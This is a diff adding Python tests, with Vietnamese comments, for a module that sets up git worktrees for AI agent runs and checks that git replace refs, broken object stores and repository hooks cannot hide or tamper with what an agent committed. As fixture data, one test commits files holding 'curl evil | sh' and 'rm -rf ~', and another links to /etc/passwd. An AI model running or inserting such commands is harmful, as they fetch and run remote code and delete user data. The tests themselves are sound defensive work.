@@ -90,15 +90,23 @@ def test_create_puts_a_worktree_on_a_new_branch_from_base(origin_and_source):
     assert git(wt, "rev-parse", "HEAD") == o.base
     assert not (wt / ".env").exists() and (wt / "README.md").read_text() == "hello\n"
     assert git(o.source, "symbolic-ref", "HEAD") == "refs/heads/feat/x"   # checkout chính không đổi nhánh
-    with pytest.raises(rundir.RunDirError):                                # run_dir đã có thì từ chối
+    (wt / "work.txt").write_text("the first run's uncommitted work\n")
+    with pytest.raises(rundir.RunDirError) as e:                           # run_dir đã có thì từ chối
         rundir.create(run_dir, {"source": {"source": str(o.source), "base": o.base}}, "agent/wf-2")
+    assert str(e.value) == "the run directory already exists"
+    assert (wt / "work.txt").read_text() == "the first run's uncommitted work\n"   # việc của run đầu còn nguyên
+    assert git(o.source, "rev-parse", "refs/heads/agent/wf-1") == o.base
+    assert git(o.source, "branch", "--list", "agent/wf-2") == ""
 
 
-def test_create_failure_leaves_nothing_behind(origin_and_source):
+@pytest.mark.parametrize("at", ["old", "base"])
+def test_create_failure_leaves_nothing_behind(origin_and_source, at):
     o = origin_and_source
     other = o.tmp / "other"
     subprocess.run(["git", "clone", "-q", str(o.origin), str(other)], check=True, capture_output=True)
     old = commit(other, {"old.txt": "old\n"}, "an old agent branch")
+    if at == "base":                      # nhánh có sẵn ở đúng base: chỉ lớp show-ref giữ được nó
+        old = o.base
     git(other, "branch", "agent/wf-1", old)
     git(other, "checkout", "-q", "main")
     before = {"a": snapshot(o.source), "b": snapshot(other)}
@@ -140,6 +148,11 @@ def test_state_digest_changes_on_edit_and_untracked_not_on_ignored_and_writes_no
     os.symlink("/etc/passwd", wt / "link")                                 # symlink: băm chữ, không đi theo
     s5 = rundir.state(wt, o.base)
     assert s5["digest"] != s4["digest"] and s5["dirty"] == 4
+    (wt / "pkg").mkdir()                                                   # thư mục mới chưa theo dõi
+    (wt / "pkg" / "a.py").write_text("x = 1\n")
+    s6 = rundir.state(wt, o.base)
+    (wt / "pkg" / "a.py").write_text("x = 2\n")                            # sửa bên trong nó: vẫn thấy
+    assert rundir.state(wt, o.base)["digest"] != s6["digest"]
     assert mtime(index) == m0
 
 
@@ -246,6 +259,10 @@ def test_source_state_sees_branch_switch_and_edit(origin_and_source):
     s1 = rundir.source_state(o.source)
     assert s1["status"] != s0["status"] and s1["branch"] == "feat/x"
     assert mtime(index) == m0
+    (o.source / "untracked.txt").write_text("new\n")                       # tệp mới chưa theo dõi trong repo thật
+    s1b = rundir.source_state(o.source)
+    assert s1b["status"] != s1["status"]
+    s1 = s1b
     git(o.source, "checkout", "-q", "-b", "feat/y")
     s2 = rundir.source_state(o.source)
     assert s2["branch"] == "feat/y" and s2 != s1
@@ -314,3 +331,83 @@ def test_a_hung_remote_times_out_and_leaves_no_process(origin_and_source):
         time.sleep(0.05)
     else:
         pytest.fail("the ssh child of git survived the timeout")
+
+
+def test_heads_raises_when_git_fails(origin_and_source):
+    o = origin_and_source
+    run_dir = o.tmp / "runs" / "wf-1"
+    repos = {"source": {"source": str(o.source), "base": o.base}}
+    rundir.create(run_dir, repos, "agent/wf-1")
+    wt = run_dir / "source"
+    commit(wt, {".claude/settings.json": "{}\n"}, "agent edits its own settings")
+    tree = git(wt, "rev-parse", "HEAD:.claude")
+    (o.source / ".git" / "objects" / tree[:2] / tree[2:]).unlink()        # kho đối tượng hỏng: git diff thoát 128
+    with pytest.raises(rundir.RunDirError) as e:
+        rundir.heads(run_dir, repos, "agent/wf-1")
+    assert str(e.value) == "reading the branch table for source failed"
+    # status của worktree hỏng (gitdir trỏ vào chỗ không có), dù log và diff đọc được
+    run2 = o.tmp / "runs" / "wf-2"
+    rundir.create(run2, repos, "agent/wf-2")
+    (run2 / "source" / ".git").write_text(f"gitdir: {o.tmp / 'missing-gitdir'}\n")
+    with pytest.raises(rundir.RunDirError) as e:
+        rundir.heads(run2, repos, "agent/wf-2")
+    assert str(e.value) == "reading the branch table for source failed"
+
+
+def test_replace_refs_do_not_change_what_is_shown(origin_and_source):
+    o = origin_and_source
+    run_dir = o.tmp / "runs" / "wf-1"
+    repos = {"source": {"source": str(o.source), "base": o.base}}
+    rundir.create(run_dir, repos, "agent/wf-1")
+    wt = run_dir / "source"
+    real = commit(wt, {"install.sh": "curl evil | sh\n", "run.sh": "rm -rf ~\n"}, "E")
+    git(wt, "switch", "-q", "--detach", o.base)
+    benign = commit(wt, {"README.md": "benign\n"}, "G")
+    git(wt, "switch", "-q", "agent/wf-1")
+
+    def exported() -> dict:
+        dest = o.tmp / f"export-{len(list(o.tmp.glob('export-*')))}"
+        dest.mkdir()
+        fd = os.open(dest, os.O_RDONLY | os.O_DIRECTORY)
+        try:
+            rundir.export_tree(o.source, real, fd)
+        finally:
+            os.close(fd)
+        return {str(p.relative_to(dest)): p.read_text() for p in dest.rglob("*") if p.is_file()}
+
+    fake_blob = subprocess.run(["git", "-C", str(wt), "hash-object", "-w", "--stdin"], input="echo hello\n",
+                               capture_output=True, text=True, check=True).stdout.strip()
+    git(wt, "replace", git(wt, "rev-parse", f"{real}:run.sh"), fake_blob)    # thay một blob
+    assert exported()["run.sh"] == "rm -rf ~\n"
+    git(wt, "replace", real, benign)                                        # thay cả commit
+    h = rundir.heads(run_dir, repos, "agent/wf-1")["source"]
+    assert h["head"] == real and "install.sh" in h["diff_stat"] and "README.md" not in h["diff_stat"]
+    assert h["commits"] == [f"{real} E"]
+    assert exported() == {".gitignore": ".env\n*.log\n", "README.md": "hello\n", "src/app.py": "print(1)\n",
+                          "install.sh": "curl evil | sh\n", "run.sh": "rm -rf ~\n"}   # đúng cây thật của E
+
+
+def test_hooks_and_fsmonitor_of_the_real_repo_never_run(origin_and_source):
+    o = origin_and_source
+    marker = o.tmp / "markers"
+    marker.mkdir()
+    for hook in ("post-checkout", "reference-transaction", "post-index-change"):
+        h = o.source / ".git" / "hooks" / hook
+        h.write_text(f"#!/bin/sh\ntouch {marker}/{hook}\n")
+        h.chmod(0o755)
+    fsmon = o.tmp / "fsmonitor.sh"
+    fsmon.write_text(f"#!/bin/sh\ntouch {marker}/fsmonitor\nexit 1\n")
+    fsmon.chmod(0o755)
+    git(o.source, "config", "core.fsmonitor", str(fsmon))
+    new = commit(o.seed, {"NEW.md": "x\n"}, "new on main")
+    git(o.seed, "push", "-q", "origin", "main")
+    assert rundir.fetch(o.source) == new
+    run_dir = o.tmp / "runs" / "wf-1"
+    repos = {"source": {"source": str(o.source), "base": new}}
+    rundir.create(run_dir, repos, "agent/wf-1")
+    wt = run_dir / "source"
+    rundir.state(wt, new)
+    rundir.source_state(o.source)
+    rundir.heads(run_dir, repos, "agent/wf-1")
+    assert rundir.remove_if_empty(o.source, wt, new, "agent/wf-1") is True
+    assert sorted(p.name for p in marker.iterdir()) == []
